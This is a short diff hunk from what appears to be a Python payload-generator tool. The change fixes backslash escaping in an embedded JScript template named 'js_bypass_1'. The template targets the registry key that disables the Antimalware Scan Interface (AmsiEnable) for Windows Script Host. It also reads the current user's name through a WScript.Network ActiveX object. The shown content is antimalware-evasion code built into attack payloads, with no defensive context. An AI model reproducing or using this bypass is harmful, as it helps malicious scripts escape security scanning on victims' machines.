@@ -27,7 +27,7 @@ try{
 if(!exit){
 """
 
-    js_bypass_1 = """\nvar regpath = "HKCU\\\\\Software\\\\Microsoft\\\\Windows Script\\\\Settings\\\\AmsiEnable";
+    js_bypass_1 = """\nvar regpath = "HKCU\\\\\\Software\\\\Microsoft\\\\Windows Script\\\\Settings\\\\AmsiEnable";
 var exit=0;													//thanks
 var WinNetwork = new ActiveXObject("WScript.Network");
 var u = WinNetwork.UserName;
